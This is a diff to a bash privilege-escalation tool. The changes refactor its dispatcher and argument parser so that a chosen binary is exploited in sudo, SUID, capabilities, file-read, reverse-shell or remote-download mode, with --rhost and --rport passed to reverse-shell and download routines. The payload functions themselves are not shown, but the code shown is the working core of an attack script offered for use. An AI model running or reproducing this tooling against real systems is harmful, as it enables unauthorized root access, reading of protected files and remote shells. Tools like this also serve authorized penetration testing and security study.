-        for supported_binary in "${SUPPORTED_CAP_BINARIES[@]}"; do
-            if [[ $supported_binary == "$normalized_binary" ]]; then
-                printf "\033[0;32m[!]\033[0m %s escalation mode selected!\n" "$binary"
-                validate=1
-                break
-            fi
-        done
-    fi
-
-    if [[ $operation_mode == "fileread" || $operation_mode == "read" || $operation_mode == "file_read" ]]; then
-        for supported_binary in "${SUPPORTED_FILE_READ_BINARIES[@]}"; do
-            if [[ $supported_binary == "$normalized_binary" ]]; then
-                printf "\033[0;32m[!]\033[0m %s escalation mode selected!\n" "$binary"
-                validate=1
-                break
-            fi
-        done
-    fi
-
-    if [[ $operation_mode == "suidbin" || $operation_mode == "suid" || $operation_mode == "SUID" ]]; then
-        for supported_binary in "${SUPPORTED_SUID_BINARIES[@]}"; do
-            if [[ $supported_binary == "$normalized_binary" ]]; then
-                printf "\033[0;32m[!]\033[0m %s escalation mode selected!\n" "$binary"
-                validate=1
-                break
-            fi
-        done
-    fi
-
-    if [[ $operation_mode == "rev_shell" || $operation_mode == "reverse_shell" || $operation_mode == "shell" || $operation_mode == "revshell" ]]; then
-        for supported_binary in "${SUPPORTED_REV_SHELL_BINARIES[@]}"; do
-            if [[ $supported_binary == "$normalized_binary" ]]; then
-                printf "\033[0;32m[!]\033[0m %s escalation mode selected!\n" "$binary"
-                validate=1
-                break
-            fi
-        done
-    fi
-
-    if [[ $validate -ne 1 ]]; then
-        printf "\033[0;31m[X]\033[0m %s not supported in this script :( \nmaybe later\n" "$binary" >&2
+    if ! prefix=$(mode_prefix "$operation_mode"); then
+        printf "\033[0;31m[X]\033[0m Unknown operation mode: %s => {sudo, SUID, capabilities, file_read, rev_shell, download}\n" "$operation_mode" >&2
         return 1
-    else
-        printf "\033[0;32m[+]\033[0m Exploiting %s...\n" "$binary"
-        modes "$binary" "$operation_mode" "$file_to_read" "$rhost" "$rport"
     fi
+
+    if [[ $prefix == sudo && $binary =~ ^sudo[[:space:]] ]]; then
+        printf "adding “sudo” is not necessary in this operation!\n" >&2
+        binary="${binary#sudo }"
+    fi
+
+    name=$(basename "${binary#sudo }")
+    fn="${prefix}_${name}"
+
+    if ! declare -F "$fn" >/dev/null; then
+        printf "\033[0;31m[X]\033[0m %s not supported in %s mode :( \nmaybe later\n" "$binary" "$operation_mode" >&2
+        return 1
+    fi
+
+    if [[ $prefix == read && -z $file ]]; then
+        echo -e "\033[0;31m[X]\033[0m Specify a file to read!\n" >&2
+        return 1
+    fi
+
+    if [[ $prefix == download && ( -z $rhost || -z $file ) ]]; then
+        echo -e "\033[0;31m[X]\033[0m download requires --rhost (source host) and --file (remote path)!\n" >&2
+        return 1
+    fi
+
+    printf "\033[0;32m[!]\033[0m %s selected for %s mode!\n" "$binary" "$operation_mode" >&2
+    printf "\033[0;32m[+]\033[0m Exploiting %s...\n" "$binary" >&2
+
+    case $prefix in
+        read) "$fn" "$binary" "$file" ;;
+        rev) "$fn" "$binary" "$rhost" "$rport" ;;
+        download) 
+            url="http://$rhost${rport:+:$rport}/$file"
+            if [[ -t 1 ]]; then
+                dest=$(basename "$file")
+                if [[ -e $dest ]]; then
+                    printf "\033[0;31m[X]\033[0m ./%s already exists — remove it, or redirect with '> path' to choose where to save\n" "$dest" >&2
+                    return 1
+                fi
+                local tmp; tmp=$(mktemp)
+                if "$fn" "$binary" "$url" "$rhost" "$rport" "$file" > "$tmp"; then
+                    mv "$tmp" "$dest"
+                    printf "\033[0;32m[+]\033[0m Saved to ./%s\n" "$dest" >&2
+                else
+                    rm -f "$tmp"
+                    printf "\033[0;31m[X]\033[0m Download failed, nothing saved\n" >&2
+                    return 1
+                fi
+            else
+                "$fn" "$binary" "$url" "$rhost" "$rport" "$file" || {
+                    printf "\033[0;31m[X]\033[0m Download failed\n" >&2
+                    return 1
+                }
+            fi ;;
+        *) "$fn" "$binary" ;;
+    esac
 }
 
 function parse_args() {
-    local bin_mode="" mode="" file_to_read="" rhost="" rport="" suid_binaries=0 sudo_binaries=0 binary_capabilities=0 help=0
-
-    if [[ $# -eq 1 && $1 == "-h" ]]; then
-        help=1
-        shift
-    fi
+    local bin_mode="" mode="" file="" rhost="" rport="" suid_binaries=0 sudo_binaries=0 binary_capabilities=0 help=0 rc=0
 
     while [[ $# -gt 0 ]]; do
         case $1 in
@@ -436,12 +394,12 @@ function parse_args() {
                 mode=$2
                 shift 2
                 ;;
-            --file_to_read|-fr)
+            -f|--file)
                 if [[ -z $2 ]]; then
-                    printf "Error: --file_to_read requires an argument\n" >&2
+                    printf "Error: -f/--file requires an argument\n" >&2
                     break
                 fi
-                file_to_read=$2
+                file=$2
                 shift 2
                 ;;
              -h|--rhost)
@@ -487,24 +445,26 @@ function parse_args() {
     done
 
     if [[ -n $bin_mode ]]; then
-        privilege_escalations "$bin_mode" "$mode" "$file_to_read" "$rhost" "$rport"
+        run_exploit "$bin_mode" "$mode" "$file" "$rhost" "$rport" || rc=$?
     fi
 
     if [[ $sudo_binaries -eq 1 ]]; then
-        list_sudo_binaries
+        list_sudo_binaries || rc=$?
     fi
 
     if [[ $binary_capabilities -eq 1 ]]; then
-        list_capabilities
+        list_capabilities || rc=$?
     fi
 
     if [[ $suid_binaries -eq 1 ]]; then
-        list_suid_binaries
+        list_suid_binaries || rc=$?
     fi
 
     if [[ $help -eq 1 ]]; then
         usage
     fi
+
+    return $rc
 }
 
 main() {
